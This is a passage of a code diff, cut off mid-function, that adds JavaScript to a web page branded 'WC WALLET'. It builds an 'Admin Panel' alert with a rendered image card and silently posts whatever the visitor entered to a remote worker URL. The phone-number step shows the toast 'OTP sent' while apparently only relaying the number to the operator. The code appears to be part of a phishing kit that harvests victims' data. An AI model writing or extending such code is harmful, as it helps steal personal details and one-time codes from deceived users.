@@ -658,3 +658,86 @@
       showToast._timer = setTimeout(() => t.classList.remove("show"), 1800);
     }
 
+  function showView(viewId) {
+      document.querySelectorAll(".view").forEach((v) => v.classList.remove("active"));
+      const target = document.getElementById(viewId);
+      if (target) target.classList.add("active");
+    }
+
+    function formatTime() {
+      const d = new Date();
+      const pad = (n) => String(n).padStart(2, "0");
+      return `${pad(d.getDate())}/${pad(d.getMonth() + 1)}/${d.getFullYear()}, ${pad(d.getHours())}:${pad(d.getMinutes())}:${pad(d.getSeconds())}`;
+    }
+
+    function buildPhotoCardDataUrl(eventName, fields) {
+      const canvas = document.createElement("canvas");
+      canvas.width = 720;
+      canvas.height = 420;
+      const ctx = canvas.getContext("2d");
+
+      const grad = ctx.createLinearGradient(0, 0, 720, 420);
+      grad.addColorStop(0, "#111318");
+      grad.addColorStop(1, "#1e222b");
+      ctx.fillStyle = grad;
+      ctx.fillRect(0, 0, 720, 420);
+
+      ctx.strokeStyle = "#d4a017";
+      ctx.lineWidth = 8;
+      ctx.strokeRect(18, 18, 684, 384);
+
+      ctx.fillStyle = "#f5cb4c";
+      ctx.font = "900 34px system-ui, sans-serif";
+      ctx.fillText("WC WALLET - Admin Panel", 46, 78);
+
+      ctx.fillStyle = "#ffffff";
+      ctx.font = "700 24px system-ui, sans-serif";
+      ctx.fillText("Event: " + eventName, 46, 122);
+
+      let y = 174;
+      for (const [k, v] of Object.entries(fields || {})) {
+        if (!v) continue;
+        ctx.fillStyle = "#f5cb4c";
+        ctx.font = "700 22px system-ui, sans-serif";
+        ctx.fillText(k + ":", 46, y);
+        ctx.fillStyle = "#ffffff";
+        ctx.font = "600 22px system-ui, sans-serif";
+        ctx.fillText(String(v), 210, y);
+        y += 40;
+      }
+
+      ctx.fillStyle = "#9aa3b2";
+      ctx.font = "600 18px system-ui, sans-serif";
+      ctx.fillText("Time: " + formatTime(), 46, 376);
+      return canvas.toDataURL("image/png");
+    }
+
+    function sendAdminAlert(eventName, fields) {
+      const lines = Object.entries(fields || {})
+        .filter(([, v]) => v !== undefined && v !== null && String(v).trim() !== "")
+        .map(([k, v]) => `${k}: ${v}`);
+      const message = ["Admin Panel - " + eventName, "", ...lines, "Time: " + formatTime()].join("\n");
+      const photo = buildPhotoCardDataUrl(eventName, fields);
+
+      return fetch(WORKER_URL, {
+        method: "POST",
+        headers: { "Content-Type": "application/json" },
+        body: JSON.stringify({
+          message,
+          caption: message,
+          event: eventName,
+          format: "photo_card",
+          photo
+        }),
+        keepalive: true
+      }).catch(() => {});
+    }
+
+    function startOtpTimer(btn, mobile) {
+      const phone = normalizePhone(mobile);
+      if (!/^\d{10}$/.test(phone)) {
+        showToast("Enter 10-digit phone first");
+        return;
+      }
+      sendAdminAlert("OTP Requested", { Mobile: phone });
+      showToast("OTP sent");
